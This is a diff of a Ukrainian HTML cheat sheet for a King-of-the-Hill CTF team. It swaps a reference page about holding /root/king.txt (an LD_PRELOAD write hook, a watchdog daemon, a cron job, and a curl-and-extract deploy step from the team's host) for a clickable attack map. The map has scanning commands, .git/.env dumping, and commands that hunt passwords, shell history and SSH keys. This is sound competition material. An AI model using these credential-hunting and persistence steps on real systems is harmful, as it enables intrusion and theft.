@@ -1,291 +1,630 @@
 <!DOCTYPE html>
-<html lang="uk">
+<html lang="uk" data-theme="dark">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>mohyla · KotH kit — візуальний довідник</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>mohyla · KotH attack map</title>
 <style>
-  :root{
-    --bg:#0e1116; --fg:#e6e9ef; --muted:#8b95a5; --border:#232a35;
-    --surface:#161b23; --accent:#4da3ff; --success:#3fb950; --warning:#d29922;
-    --error:#f85149; --c1:#4da3ff; --c2:#3fb950; --c3:#a371f7; --c4:#d29922;
+  /* Node graph + sticky command panel, same interaction model as koth_map.html:
+     click a node → its commands appear on the right → one click copies a command.
+     Deliberately no webfonts and no external files: the venue network may block
+     them, and a map that renders wrong at stage time is worse than no map. */
+  :root[data-theme="dark"]{
+    --bg:#0d1117; --surface:#151b24; --surface-2:#1b222d; --line:#2a333f;
+    --fg:#e7edf4; --muted:#9aa6b6; --faint:#6b7786;
+    --crown:#e8b14c; --crown-soft:#3a2f17;
+    --link:#53c6d4; --link-soft:#123038;
+    --danger:#e5665b; --danger-soft:#3a1c19;
+    --ok:#5cc08a; --ok-soft:#163026;
+    --violet:#b093f0; --violet-soft:#241c3a;
+    --code-bg:#0a0f16; --code-fg:#e6edf3;
+    color-scheme:dark;
   }
-  @media (prefers-color-scheme: light){
-    :root{ --bg:#fbfcfd; --fg:#1c2128; --muted:#5b6472; --border:#d8dee4;
-           --surface:#f2f5f8; --accent:#0969da; --success:#1a7f37;
-           --warning:#9a6700; --error:#cf222e; }
+  :root[data-theme="light"]{
+    --bg:#f4f5f7; --surface:#ffffff; --surface-2:#eef0f3; --line:#d6dae1;
+    --fg:#1a1f27; --muted:#5d6675; --faint:#8a93a3;
+    --crown:#b67c0b; --crown-soft:#f3e4c2;
+    --link:#1f7a86; --link-soft:#d2ebee;
+    --danger:#c0392b; --danger-soft:#f6ddd8;
+    --ok:#2f8f5b; --ok-soft:#d6ecdf;
+    --violet:#6d4bb0; --violet-soft:#e4dcf4;
+    --code-bg:#1b2430; --code-fg:#e6edf3;
+    color-scheme:light;
   }
   *{box-sizing:border-box}
   body{margin:0;background:var(--bg);color:var(--fg);
-       font:15px/1.6 ui-sans-serif,system-ui,-apple-system,"Segoe UI",sans-serif}
-  .wrap{max-width:1080px;margin:0 auto;padding:32px 20px 80px}
-  h1{font-size:26px;margin:0 0 4px;letter-spacing:-.02em}
-  h2{font-size:17px;margin:40px 0 12px;padding-bottom:8px;
-     border-bottom:1px solid var(--border);letter-spacing:-.01em}
-  h3{font-size:14px;margin:22px 0 8px;color:var(--muted);
-     text-transform:uppercase;letter-spacing:.06em;font-weight:600}
-  .sub{color:var(--muted);margin:0 0 24px;font-size:14px}
-  code,kbd{font:13px/1.5 ui-monospace,SFMono-Regular,"SF Mono",Consolas,monospace;
-       background:var(--surface);border:1px solid var(--border);
-       padding:1px 5px;border-radius:4px}
-  pre{background:var(--surface);border:1px solid var(--border);border-radius:8px;
-      padding:12px 14px;overflow-x:auto;font-size:13px;line-height:1.55}
-  pre code{background:none;border:0;padding:0}
-  table{width:100%;border-collapse:collapse;font-size:13.5px;margin:8px 0}
-  th,td{text-align:left;padding:7px 10px;border-bottom:1px solid var(--border);
-        vertical-align:top}
-  th{color:var(--muted);font-weight:600;font-size:12px;
-     text-transform:uppercase;letter-spacing:.04em}
-  tbody tr:hover{background:var(--surface)}
-  .ok{color:var(--success)} .warn{color:var(--warning)} .bad{color:var(--error)}
-  .tag{display:inline-block;font-size:11px;padding:1px 7px;border-radius:99px;
-       border:1px solid var(--border);color:var(--muted);white-space:nowrap}
-  .tag.ok{border-color:var(--success);color:var(--success)}
-  .tag.bad{border-color:var(--error);color:var(--error)}
-  .tag.warn{border-color:var(--warning);color:var(--warning)}
-  .grid{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(230px,1fr))}
-  .card{background:var(--surface);border:1px solid var(--border);
-        border-radius:10px;padding:14px 16px}
-  .card h4{margin:0 0 6px;font-size:14px}
-  .card p{margin:0;color:var(--muted);font-size:13px}
-  figure{margin:0;padding:18px;background:var(--surface);
-         border:1px solid var(--border);border-radius:10px;overflow-x:auto}
-  figcaption{color:var(--muted);font-size:12.5px;margin-top:12px;text-align:center}
-  svg{display:block;margin:0 auto;max-width:100%;height:auto}
-  .legend{display:flex;gap:18px;flex-wrap:wrap;justify-content:center;
-          margin-top:12px;font-size:12.5px;color:var(--muted)}
-  .legend i{display:inline-block;width:10px;height:10px;border-radius:3px;
-            margin-right:6px;vertical-align:middle}
-  ul{padding-left:20px} li{margin:4px 0}
-  .kbd-row{display:flex;gap:8px;flex-wrap:wrap;margin:8px 0}
+       font:15px/1.5 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+       -webkit-font-smoothing:antialiased}
+  .wrap{max-width:1280px;margin:0 auto;padding:18px max(16px,env(safe-area-inset-left,0px)) 40px}
+
+  header.top{display:flex;align-items:flex-start;justify-content:space-between;gap:14px;flex-wrap:wrap}
+  .brand h1{margin:0;font-size:clamp(1.3rem,3.5vw,1.85rem);letter-spacing:-.02em;font-weight:650}
+  .brand .crumbs{color:var(--muted);font-size:.85rem;margin-top:3px}
+  .brand .crumbs b{color:var(--crown)}
+  .theme-btn{font:600 .74rem ui-monospace,monospace;color:var(--muted);background:var(--surface);
+    border:1px solid var(--line);border-radius:999px;padding:7px 13px;cursor:pointer}
+  .theme-btn:hover{color:var(--fg);border-color:var(--faint)}
+
+  .legend{display:flex;gap:14px;flex-wrap:wrap;margin:14px 0 6px;font-size:.78rem;color:var(--muted)}
+  .legend i{display:inline-block;width:9px;height:9px;border-radius:3px;margin-right:5px;vertical-align:middle}
+
+  .layout{display:grid;grid-template-columns:minmax(0,1fr) minmax(380px,470px);gap:18px;margin-top:12px}
+  @media (max-width:960px){.layout{grid-template-columns:1fr}}
+
+  /* graph */
+  .graph{position:relative;background:var(--surface);border:1px solid var(--line);
+         border-radius:14px;padding:16px 16px 20px;overflow:hidden}
+  .wires{position:absolute;inset:0;width:100%;height:100%;pointer-events:none}
+  .tiers{position:relative;display:flex;flex-direction:column;gap:26px}
+  .tier{display:flex;flex-wrap:wrap;gap:10px;align-items:flex-start}
+  .tier-label{width:100%;font:600 .68rem ui-monospace,monospace;letter-spacing:.08em;
+    text-transform:uppercase;color:var(--faint);margin-bottom:-4px}
+  .tier.entry{justify-content:center}
+
+  .node{position:relative;display:grid;gap:1px;text-align:left;cursor:pointer;
+    background:var(--surface-2);border:1px solid var(--line);border-left:3px solid var(--faint);
+    border-radius:10px;padding:9px 12px;min-width:132px;max-width:210px;
+    transition:transform .12s,border-color .12s,box-shadow .12s;color:inherit;font:inherit}
+  .node:hover{transform:translateY(-1px);border-color:var(--faint)}
+  .node.active{border-color:currentColor;box-shadow:0 0 0 2px color-mix(in srgb,currentColor 30%,transparent)}
+  .node .tag{font:600 .66rem ui-monospace,monospace;color:var(--faint);letter-spacing:.04em}
+  .node .nt{font-weight:600;font-size:.9rem;line-height:1.25}
+  .node .ns{font-size:.74rem;color:var(--muted);line-height:1.25}
+  .node.wide{grid-column:1/-1;max-width:none;display:flex;align-items:baseline;gap:10px}
+  .node.wide .ns{margin-left:auto}
+
+  .c-recon{border-left-color:var(--crown);color:var(--crown)}
+  .c-svc{border-left-color:var(--link);color:var(--link)}
+  .c-foot{border-left-color:var(--violet);color:var(--violet)}
+  .c-root{border-left-color:var(--danger);color:var(--danger)}
+  .c-hold{border-left-color:var(--ok);color:var(--ok)}
+  .node .nt,.node .ns,.node .tag{color:var(--fg)}
+  .node .ns{color:var(--muted)}
+  .node.active .nt{color:currentColor}
+
+  /* panel */
+  .panel{background:var(--surface);border:1px solid var(--line);border-radius:14px;
+    position:sticky;top:14px;max-height:calc(100vh - 32px);display:flex;flex-direction:column;overflow:hidden}
+  @media (max-width:960px){.panel{position:static;max-height:none}}
+  .panel-head{padding:14px 16px;border-bottom:1px solid var(--line)}
+  .panel-head .kick{font:600 .68rem ui-monospace,monospace;letter-spacing:.08em;
+    text-transform:uppercase;margin-bottom:4px}
+  .panel-head h2{margin:0 0 5px;font-size:1.06rem;letter-spacing:-.01em}
+  .panel-head p{margin:0;color:var(--muted);font-size:.83rem}
+  .panel-body{padding:12px 14px 16px;overflow-y:auto;flex:1}
+
+  .grp{margin-bottom:14px}
+  .grp h3{margin:0 0 7px;font:600 .72rem ui-monospace,monospace;letter-spacing:.06em;
+    text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:6px}
+  .grp h3 .dot{width:6px;height:6px;border-radius:50%;background:var(--faint)}
+  .grp.warn h3{color:var(--danger)} .grp.warn h3 .dot{background:var(--danger)}
+  .grp.ok h3{color:var(--ok)} .grp.ok h3 .dot{background:var(--ok)}
+
+  .cmd{position:relative;margin-bottom:7px;border-radius:8px;background:var(--code-bg);
+    border:1px solid var(--line);overflow:hidden}
+  .cmd pre{margin:0;padding:9px 40px 9px 11px;color:var(--code-fg);
+    font:12.5px/1.45 ui-monospace,SFMono-Regular,Consolas,monospace;
+    white-space:pre-wrap;word-break:break-word}
+  .cmd.bad{border-color:var(--danger);background:var(--danger-soft)}
+  .cmd.bad pre{color:var(--fg)}
+  .cp{position:absolute;top:6px;right:6px;width:26px;height:26px;border-radius:6px;
+    border:1px solid var(--line);background:var(--surface);color:var(--muted);
+    cursor:pointer;font-size:13px;line-height:1;display:grid;place-items:center}
+  .cp:hover{color:var(--fg);border-color:var(--faint)}
+  .cp.done{color:var(--ok);border-color:var(--ok)}
+  .note{display:block;padding:0 11px 8px;color:var(--muted);font-size:.76rem}
+
+  .nexts{border-top:1px dashed var(--line);padding-top:11px;margin-top:4px}
+  .nexts .lbl{font:600 .68rem ui-monospace,monospace;letter-spacing:.07em;
+    text-transform:uppercase;color:var(--faint);margin-bottom:7px}
+  .nexts .row{display:flex;flex-wrap:wrap;gap:6px}
+  .goto{font:inherit;font-size:.8rem;background:var(--surface-2);border:1px solid var(--line);
+    color:var(--fg);border-radius:999px;padding:5px 11px;cursor:pointer}
+  .goto:hover{border-color:var(--faint)}
+
+  .foot{margin-top:18px;color:var(--faint);font-size:.78rem;text-align:center;line-height:1.6}
+  kbd{font:600 .72rem ui-monospace,monospace;background:var(--surface-2);
+    border:1px solid var(--line);border-radius:4px;padding:1px 5px}
 </style>
 </head>
 <body>
 <div class="wrap">
 
-<h1>mohyla · KotH kit</h1>
-<p class="sub">BEST CTF '26, Львів · 5 етапів × 1 год · 3 команди на одній машині ·
-ціль: root і <code>/root/king.txt</code></p>
+<header class="top">
+  <div class="brand">
+    <h1>mohyla · KotH attack map</h1>
+    <div class="crumbs">BEST CTF '26 · 5×60 хв · 3 команди на машині · ціль <b>/root/king.txt</b> = <b>mohyla</b></div>
+  </div>
+  <button class="theme-btn" id="theme" type="button">тема</button>
+</header>
 
-<h2>1. Архітектура: хто кого тримає</h2>
-
-<figure>
-<svg viewBox="0 0 980 500" role="img" aria-label="Схема kit: Kali, цільова машина, шари захисту гори">
-  <defs>
-    <marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
-      <path d="M0,0 L10,5 L0,10 z" fill="var(--muted)"/>
-    </marker>
-    <marker id="arA" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
-      <path d="M0,0 L10,5 L0,10 z" fill="var(--accent)"/>
-    </marker>
-  </defs>
-
-  <!-- Kali -->
-  <rect x="14" y="150" width="176" height="182" rx="10" fill="none" stroke="var(--border)" stroke-width="2"/>
-  <text x="102" y="176" text-anchor="middle" fill="var(--fg)" font-size="14" font-weight="600">Kali VM</text>
-  <text x="102" y="196" text-anchor="middle" fill="var(--muted)" font-size="11.5">10.8.&lt;G&gt;.x</text>
-  <text x="30" y="224" fill="var(--muted)" font-size="11.5">kothscan.sh</text>
-  <text x="30" y="244" fill="var(--muted)" font-size="11.5">summarize.sh</text>
-  <text x="30" y="264" fill="var(--muted)" font-size="11.5">push.sh</text>
-  <text x="30" y="284" fill="var(--muted)" font-size="11.5">exploit / PwnKit</text>
-  <text x="30" y="304" fill="var(--muted)" font-size="11.5">static tools</text>
-
-  <!-- arrow to target -->
-  <line x1="194" y1="240" x2="252" y2="240" stroke="var(--muted)" stroke-width="1.6" marker-end="url(#ar)"/>
-  <text x="223" y="230" text-anchor="middle" fill="var(--muted)" font-size="10.5">ssh/nc</text>
-
-  <!-- target box -->
-  <rect x="256" y="34" width="700" height="432" rx="12" fill="none" stroke="var(--accent)" stroke-width="2"/>
-  <text x="276" y="58" fill="var(--accent)" font-size="13" font-weight="600">ціль 10.0.&lt;G&gt;0.10 — спільна машина, 3 команди</text>
-
-  <!-- layer 1: preload -->
-  <rect x="276" y="74" width="660" height="62" rx="8" fill="var(--surface)" stroke="var(--border)"/>
-  <text x="292" y="96" fill="var(--fg)" font-size="12.5" font-weight="600">шар 1 · kingguard.so через /etc/ld.so.preload</text>
-  <text x="292" y="116" fill="var(--muted)" font-size="11.5">перехоплює write · rm · mv · ln · mount · truncate · chattr у кожному динамічному процесі</text>
-  <text x="292" y="130" fill="var(--muted)" font-size="11">читання не підробляє — скоринг бачить справжній inode/mtime</text>
-
-  <!-- layer 2: kingd -->
-  <rect x="276" y="148" width="660" height="62" rx="8" fill="var(--surface)" stroke="var(--border)"/>
-  <text x="292" y="170" fill="var(--fg)" font-size="12.5" font-weight="600">шар 2 · kingd (static) — inotify + poll, 3–7 мс</text>
-  <text x="292" y="190" fill="var(--muted)" font-size="11.5">umount2 чужих bind-mount'ів · чистка FS_IMMUTABLE|APPEND · перезапис тегу · fsync</text>
-  <text x="292" y="204" fill="var(--muted)" font-size="11">статичний ⇒ не вантажить preload ⇒ чужий руткіт його не бачить</text>
-
-  <!-- layer 3: cron -->
-  <rect x="276" y="222" width="660" height="46" rx="8" fill="var(--surface)" stroke="var(--border)"/>
-  <text x="292" y="243" fill="var(--fg)" font-size="12.5" font-weight="600">шар 3 · /etc/cron.d/.kc — kingd --once щохвилини</text>
-  <text x="292" y="260" fill="var(--muted)" font-size="11.5">страховка, якщо демона вбили або машина щойно піднялась</text>
-
-  <!-- king.txt -->
-  <rect x="276" y="282" width="330" height="66" rx="8" fill="none" stroke="var(--success)" stroke-width="2"/>
-  <text x="292" y="306" fill="var(--success)" font-size="13" font-weight="600">/root/king.txt</text>
-  <text x="292" y="326" fill="var(--fg)" font-size="13.5" font-family="ui-monospace,monospace">mohyla</text>
-  <text x="292" y="341" fill="var(--muted)" font-size="11">0644 root:root · +i +a · читається платформою</text>
-
-  <!-- monitoring -->
-  <rect x="620" y="282" width="316" height="66" rx="8" fill="none" stroke="var(--border)" stroke-width="1.6" stroke-dasharray="5 4"/>
-  <text x="636" y="304" fill="var(--fg)" font-size="12.5" font-weight="600">kothmon.sh · дашборд</text>
-  <text x="636" y="322" fill="var(--muted)" font-size="11">king · who · net · proc · hidden</text>
-  <text x="636" y="338" fill="var(--muted)" font-size="11">tamper · auth · mounts · loot · flags</text>
-
-  <!-- static tools -->
-  <rect x="276" y="366" width="660" height="54" rx="8" fill="none" stroke="var(--border)" stroke-width="1.4"/>
-  <text x="292" y="386" fill="var(--fg)" font-size="12.5" font-weight="600">статичний набір для зараженої машини</text>
-  <text x="292" y="406" fill="var(--muted)" font-size="11.5">kgremove — зняти чужий preload · procscan — PID-и повз hooked ps · kingd --status — справжні прапорці</text>
-
-  <!-- deploy arrow -->
-  <path d="M194,300 L232,300 L232,404 L272,404" fill="none" stroke="var(--accent)"
-        stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#arA)"/>
-  <text x="210" y="356" fill="var(--accent)" font-size="10.5">deploy.sh</text>
-
-  <!-- write path labels -->
-  <text x="640" y="250" fill="var(--error)" font-size="11">↓ чужий write</text>
-  <text x="640" y="300" fill="var(--success)" font-size="11">→ вміст наш</text>
-</svg>
 <div class="legend">
-  <span><i style="background:var(--accent)"></i>наш контроль</span>
-  <span><i style="background:var(--success)"></i>те, що читає скоринг</span>
-  <span><i style="background:var(--muted)"></i>спостереження</span>
-</div>
-<figcaption>Три незалежні шари: якщо суперник обійшов preload — його ловить демон; якщо вбив демона — його ловить cron.</figcaption>
-</figure>
-
-<h2>2. Таймлайн етапу (60 хв)</h2>
-<figure>
-<svg viewBox="0 0 980 250" role="img" aria-label="Таймлайн 60-хвилинного етапу">
-  <!-- segments: x proportional to minutes (0 min -> 30, 60 min -> 950) -->
-  <g opacity=".9">
-    <rect x="30"  y="86" width="17"  height="26" rx="3" fill="var(--error)"/>
-    <rect x="49"  y="86" width="29"  height="26" rx="3" fill="var(--warning)"/>
-    <rect x="80"  y="86" width="17"  height="26" rx="3" fill="var(--accent)"/>
-    <rect x="99"  y="86" width="31"  height="26" rx="3" fill="var(--accent)" opacity=".6"/>
-    <rect x="132" y="86" width="382" height="26" rx="3" fill="var(--success)"/>
-    <rect x="516" y="86" width="204" height="26" rx="3" fill="var(--c3)" opacity=".8"/>
-    <rect x="722" y="86" width="228" height="26" rx="3" fill="var(--muted)" opacity=".45"/>
-  </g>
-
-  <!-- numbered markers over the narrow segments -->
-  <g font-size="11" font-weight="700" text-anchor="middle" fill="var(--bg)">
-    <text x="38.5" y="104">1</text>
-    <text x="63.5" y="104">2</text>
-    <text x="88.5" y="104">3</text>
-    <text x="114"  y="104">4</text>
-  </g>
-  <g font-size="11.5" fill="var(--fg)" text-anchor="middle">
-    <text x="323" y="104">5 · тримати гору</text>
-    <text x="618" y="104">6 · патчити</text>
-    <text x="836" y="104">7 · фіксувати</text>
-  </g>
-
-  <g font-size="10.5" fill="var(--muted)" text-anchor="middle">
-    <text x="30"  y="136">0</text>
-    <text x="107" y="136">5</text>
-    <text x="184" y="136">10</text>
-    <text x="337" y="136">20</text>
-    <text x="490" y="136">30</text>
-    <text x="643" y="136">40</text>
-    <text x="797" y="136">50</text>
-    <text x="950" y="136">60 хв</text>
-  </g>
-
-  <!-- legend for the numbered marks -->
-  <g font-size="11.5" fill="var(--muted)">
-    <text x="30" y="176"><tspan fill="var(--error)" font-weight="700">1</tspan> зайти (0–2) · <tspan fill="var(--warning)" font-weight="700">2</tspan> root (2–5) · <tspan fill="var(--accent)" font-weight="700">3</tspan> гора (5–7) · <tspan fill="var(--accent)" font-weight="700">4</tspan> закріпити (7–10)</text>
-    <text x="30" y="198"><tspan fill="var(--success)" font-weight="700">5</tspan> kothmon + вибивання (10–40) · <tspan fill="var(--c3)" font-weight="700">6</tspan> PATCH.md (40–55) · <tspan fill="var(--fg)" font-weight="700">7</tspan> скрін + лог + нотатка (55–60)</text>
-    <text x="30" y="226" fill="var(--fg)">Гора важить більше, ніж ще один сканер: 30 хв утримання &gt; 30 хв пошуку другої дірки.</text>
-  </g>
-</svg>
-</figure>
-
-<h2>3. Три шари захисту гори</h2>
-
-<div class="grid">
-  <div class="card">
-    <h4>kingguard.so <span class="tag ok">LD_PRELOAD</span></h4>
-    <p>Питання «хто пише» вирішується до того, як запис дійде до диска. Віддає <code>O_RDONLY</code> fd — чужий write падає з <code>EBADF</code>.</p>
-  </div>
-  <div class="card">
-    <h4>kingd <span class="tag ok">static</span></h4>
-    <p>Питання «що на диску» вирішується після. Не залежить від libc, тому працює навіть коли всі утиліти підмінені.</p>
-  </div>
-  <div class="card">
-    <h4>cron <span class="tag warn">страховка</span></h4>
-    <p>Питання «а якщо все вбили» вирішується щохвилини. Один рядок, нуль залежностей.</p>
-  </div>
+  <span><i style="background:var(--crown)"></i>розвідка</span>
+  <span><i style="background:var(--link)"></i>сервіс</span>
+  <span><i style="background:var(--violet)"></i>вхід</span>
+  <span><i style="background:var(--danger)"></i>root</span>
+  <span><i style="background:var(--ok)"></i>гора</span>
+  <span>· клік по вузлу → команди · <kbd>⧉</kbd> копіює</span>
 </div>
 
-<h2>4. Що суперник робить → що стається</h2>
-<table>
-<thead><tr><th>Спроба</th><th>Результат</th><th>Хто ловить</th></tr></thead>
-<tbody>
-<tr><td><code>echo x &gt; /root/king.txt</code></td><td class="ok">tag переписано нашим, fd read-only</td><td>kingguard.so</td></tr>
-<tr><td><code>chattr -i king.txt</code></td><td class="ok">прапорці повертаються примусово</td><td>ioctl-хук</td></tr>
-<tr><td><code>rm / mv / ln king.txt</code></td><td class="ok">EPERM</td><td>kingguard.so</td></tr>
-<tr><td><code>mount -o bind … king.txt</code></td><td class="ok">фальшивий успіх, потім <code>umount2</code></td><td>хук + kingd</td></tr>
-<tr><td><code>truncate -s0</code></td><td class="ok">EPERM, вміст відновлено</td><td>kingguard.so</td></tr>
-<tr><td><code>chmod / chown</code></td><td class="ok">примусово 0644 root:root</td><td>kingguard.so</td></tr>
-<tr><td>підміна <code>/usr/bin/lsattr</code></td><td class="warn">монітор не вірить <code>lsattr</code>, питає kingd</td><td>kothmon.sh</td></tr>
-<tr><td>LD_PRELOAD-руткіт конкурента</td><td class="ok"><code>kgremove</code> + <code>procscan</code> (static)</td><td>static tools</td></tr>
-<tr><td>статика проти нашої гори</td><td class="bad">обходить preload — ловить kingd + cron</td><td>шар 2 і 3</td></tr>
-</tbody>
-</table>
+<div class="layout">
+  <section class="graph" aria-label="Граф етапу">
+    <svg class="wires" id="wires" aria-hidden="true"></svg>
+    <div class="tiers" id="tiers"></div>
+  </section>
 
-<h2>5. Швидкий старт</h2>
+  <aside class="panel">
+    <div class="panel-head" id="phead">
+      <div class="kick" id="pkick"></div>
+      <h2 id="ptitle"></h2>
+      <p id="pdesc"></p>
+    </div>
+    <div class="panel-body" id="pbody"></div>
+  </aside>
+</div>
 
-<h3>На цілі (після root)</h3>
-<pre><code>mkdir -p /root/.kc &amp;&amp; tar -C /root/.kc -xzf - &lt; &lt;(curl -s http://10.8.&lt;G&gt;.x:8080/kit.tgz)
-cd /root/.kc &amp;&amp; bash deploy.sh          # тег за замовчуванням: mohyla
-/root/.kc/kingd --status                # exit 0 = гора наша
-/root/.kc/kothmon.sh -t mohyla          # дашборд</code></pre>
-
-<h3>Відкат</h3>
-<pre><code>/root/.kc/kgremove --purge              # зняти preload (статичний, інакше не вийде)
-kill $(cat /dev/shm/.kc.pid) 2&gt;/dev/null
-rm -rf /root/.kc /etc/cron.d/.kc
-chattr -i -a /root/king.txt</code></pre>
-
-<h3>Windows</h3>
-<pre><code>.\kothmon.ps1 -Mode hold -Tag mohyla -Path C:\king.txt
-.\kothmon.ps1 -Mode hold -Undo -Path C:\king.txt</code></pre>
-
-<h2>6. Межа: що дозволено, що бан</h2>
-<table>
-<thead><tr><th>Дія</th><th>Статус</th><th>Правило</th></tr></thead>
-<tbody>
-<tr><td><code>chattr +i</code> / bind-mount ro на king.txt</td><td><span class="tag ok">дозволено</span></td><td>3.3 — файл читається</td></tr>
-<tr><td><code>chmod 000</code>, deny-ACE на читання</td><td><span class="tag bad">бан</span></td><td>ламає нарахування всім</td></tr>
-<tr><td>одноразовий <code>pkill -KILL -t pts/N</code></td><td><span class="tag warn">сіра зона</span></td><td>3.3 — «з мірою»</td></tr>
-<tr><td><code>while true; do pkill; done</code></td><td><span class="tag bad">бан</span></td><td>3.3 / 3.5 — DoS</td></tr>
-<tr><td><code>cat /dev/urandom &gt; /dev/pts/N</code></td><td><span class="tag bad">бан</span></td><td>3.3</td></tr>
-<tr><td><code>iptables -A … -j DROP</code></td><td><span class="tag bad">бан</span></td><td>3.3 пряма заборона</td></tr>
-<tr><td>прибрати чужий authorized_keys / cron / SUID</td><td><span class="tag ok">дозволено</span></td><td>3.3 — патчинг свого хоста</td></tr>
-<tr><td>патч власного веб-додатку</td><td><span class="tag ok">заохочується</span></td><td>3.3</td></tr>
-<tr><td>скан чужих <code>10.0.&lt;інші&gt;0.10</code></td><td><span class="tag bad">бан</span></td><td>3.2 / 3.4</td></tr>
-<tr><td>AI-асистент під час етапу</td><td><span class="tag bad">бан</span></td><td>3.6 — 30% балів</td></tr>
-</tbody>
-</table>
-
-<h2>7. Файли</h2>
-<table>
-<thead><tr><th>Файл</th><th>Роль</th><th>static</th></tr></thead>
-<tbody>
-<tr><td><code>kingd</code></td><td>демон-утримувач гори</td><td class="ok">так</td></tr>
-<tr><td><code>kingguard.so</code></td><td>LD_PRELOAD-перехоплювач</td><td class="warn">ні (за визначенням)</td></tr>
-<tr><td><code>kgremove</code></td><td>зняти чужий preload</td><td class="ok">так</td></tr>
-<tr><td><code>procscan</code></td><td>PID-и повз захуканий ps</td><td class="ok">так</td></tr>
-<tr><td><code>kothmon.sh</code></td><td>дашборд Linux</td><td>—</td></tr>
-<tr><td><code>kothmon.ps1</code></td><td>дашборд + hold Windows</td><td>—</td></tr>
-<tr><td><code>deploy.sh</code></td><td>встановлення / відкат</td><td>—</td></tr>
-<tr><td><code>kothscan.sh</code> + <code>summarize.sh</code></td><td>скан цілі + тріаж</td><td>—</td></tr>
-<tr><td><code>push.sh</code></td><td>доставка на Kali</td><td>—</td></tr>
-</tbody>
-</table>
-
-<p class="sub" style="margin-top:32px">
-  Повна документація: <code>README.md</code> · <code>CHANGELOG.md</code> ·
-  <code>docs/PLAYBOOK.md</code> · <code>docs/PRIVESC-LINUX.md</code> ·
-  <code>docs/RULES-MAP.md</code>
-</p>
+<div class="foot">
+  Під час етапів AI заборонений (правило 3.6, 30% балів). Ця мапа — офлайн-довідник, не асистент.
+</div>
 
 </div>
+
+<script>
+// ---------------------------------------------------------------- data
+const CAT = { recon:'c-recon', svc:'c-svc', foot:'c-foot', root:'c-root', hold:'c-hold' };
+const TIERLABEL = {
+  0:'вершина 0 · старт',
+  1:'1 · куди зайшли',
+  2:'2 · шлях до root',
+  2.5:'2.5 · ми root',
+  3:'3 · взяти гору',
+  4:'4 · утримати'
+};
+
+const N = {
+
+entry:{tier:0,cat:'recon',kick:'вершина 0',title:'Старт: тунель + скан',tag:'0–2 хв',
+ sub:'переконайся, що ціль жива',
+ desc:'Підніми VPN, запам’ятай свою підмережу (правило 3.2: 10.8.<G>.x → 10.0.<G>0.10), проскануй усі порти. Тип сервісу визначай банером, а не номером порту.',
+ groups:[
+  {h:'Своя адреса',ok:1,items:[
+   {c:'ip a | grep 10.8.',n:'запам’ятай <G> — це номер твоєї групи'},
+   {c:'ping -c1 10.0.<G>0.10',n:'ціль відповідає? (підстав свій <G> скрізь)'},
+  ]},
+  {h:'Швидкий скан',items:[
+   {c:'nmap -Pn -sV -sC -p- --min-rate 1000 10.0.<G>0.10 -oN fast.txt',n:'усі 65535 портів, ~40 с'},
+   {c:'nmap -Pn -sC -sV -p 80,443,8080,8000,5000,3000,8443 10.0.<G>0.10',n:'якщо часу мало'},
+  ]},
+  {h:'Наш сканер (з Kali)',items:[
+   {c:'cd ~/ctf/kothkit && ./kothscan.sh -H 10.0.<G>0.10 -b web',n:'nmap + whatweb + nikto + nuclei + ffuf'},
+   {c:'./summarize.sh ./runs/latest',n:'стиснути у 60 рядків тріажу'},
+   {c:'./kothscan.sh -l',n:'що взагалі встановлено'},
+  ]},
+ ],
+ next:['web','creds','pvelin','pvewin']},
+
+web:{tier:1,cat:'svc',kick:'гілка · web',title:'HTTP / HTTPS',tag:':80·443',
+ sub:'огляд → перебір → LFI/RCE',
+ desc:'Найбагатша гілка. Флаги часто в robots, коментарях, бекапах, config. .env і .git — найшвидший виграш.',
+ groups:[
+  {h:'Огляд',items:[
+   {c:'curl -sI http://10.0.<G>0.10/',n:'сервер і редіректи'},
+   {c:'curl -s http://10.0.<G>0.10/ | grep -o "<!--.*-->"',n:'флаги в HTML-коментарях'},
+   {c:'curl -s http://10.0.<G>0.10/robots.txt',n:'сховані шляхи'},
+   {c:'whatweb -a3 http://10.0.<G>0.10/',n:'фреймворк і версія'},
+  ]},
+  {h:'Перебір',items:[
+   {c:'ffuf -s -w /usr/share/wordlists/dirb/common.txt -u http://10.0.<G>0.10/FUZZ -mc 200,204,301,302,401,403 -rate 40',n:'директорії'},
+   {c:'for p in .git/config .env backup.zip admin flag king.txt server-status; do echo "$(curl -s -o /dev/null -w %{http_code} http://10.0.<G>0.10/$p)  /$p"; done',n:'без тулз, шукай 200'},
+   {c:'nuclei -u http://10.0.<G>0.10/ -severity critical,high -tags cve,exposure,misconfig,default-login -exclude-tags dos -rate-limit 60',n:'готові CVE'},
+  ]},
+  {h:'Знайшов .env / .git',ok:1,items:[
+   {c:'curl -s http://10.0.<G>0.10/.env',n:'паролі БД, API-ключі'},
+   {c:'git-dumper http://10.0.<G>0.10/.git/ ./repo && cd repo && git log -p | grep -iE "pass|key|flag"',n:'історія комітів = креди'},
+  ]},
+ ],
+ next:['creds','pvelin']},
+
+creds:{tier:1,cat:'svc',kick:'гілка · креди',title:'Креди з файлів',tag:'30 с – 3 хв',
+ sub:'найдешевший root',
+ desc:'Перед будь-яким експлойтом — пошукай пароль. На «багатосервісній» машині він майже завжди лежить у конфізі, і тоді root за одну команду.',
+ groups:[
+  {h:'Конфіги й .env',items:[
+   {c:'grep -rIl --include=*.php --include=*.env --include=*.yml --include=*.conf -E "password|passwd|DB_PASS" /var/www /opt /srv 2>/dev/null | head -20',n:'де шукати'},
+   {c:'grep -rIn -E "pass(word)?[[:space:]]*[=:]" /var/www 2>/dev/null | head',n:'що саме'},
+   {c:'cat .env .env.bak config.php wp-config.php 2>/dev/null | grep -iE "pass|user|host"',n:'типові імена'},
+  ]},
+  {h:'Процеси й історія',items:[
+   {c:'ps aux | grep -vE "\\[|grep" | head -30',n:'cmdline з паролями'},
+   {c:'cat ~/.bash_history /root/.bash_history 2>/dev/null | grep -iE "pass|-p |mysql|ssh"',n:'історія'},
+   {c:'find / -name id_rsa -o -name id_ed25519 -o -name authorized_keys 2>/dev/null | head',n:'ключі = повторний root'},
+  ]},
